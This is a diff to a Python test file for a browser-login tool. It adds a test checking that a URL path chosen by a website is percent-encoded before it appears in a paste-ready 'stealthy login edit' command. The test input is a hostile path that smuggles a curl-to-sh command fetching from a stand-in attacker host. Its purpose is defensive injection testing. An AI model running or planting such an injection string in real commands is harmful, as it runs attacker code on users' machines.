@@ -9,6 +9,8 @@ site whose root never shows the session is in test_login_flow.py.
 
 from __future__ import annotations
 
+import urllib.parse
+
 import pytest
 
 from stealth_chrome_devtools_mcp.embedded import (
@@ -138,6 +140,19 @@ def test_the_hint_names_the_edit_command_and_the_page_seen_signing_out():
     )
     assert "utm" not in said
     assert "`" not in said
+
+
+def test_a_page_the_site_named_is_encoded_in_the_hint_as_it_is_in_next():
+    """2.2: browsers leave ``; $ ( ) | & '`` unencoded in a path, so a path the SITE
+    chose was printed raw in a command a person pastes (here and in ``login why``)."""
+    path = "/x;curl$IFS'evil.example/p'|sh(a)&b`c`"
+    said = login_home.advice(
+        "x", "newegg", "https://partner.newegg.com/", f"https://a.newegg.com{path}"
+    )
+    command = said.split("stealthy login edit newegg --home-url ", 1)[1]
+    assert not set(command) & set(";$'|()&` ")
+    assert urllib.parse.unquote(urllib.parse.urlsplit(command).path) == path
+    assert command == login_frames.command_address(f"https://a.newegg.com{path}")
 
 
 def test_the_hint_says_what_to_give_when_no_page_was_seen_signing_out():
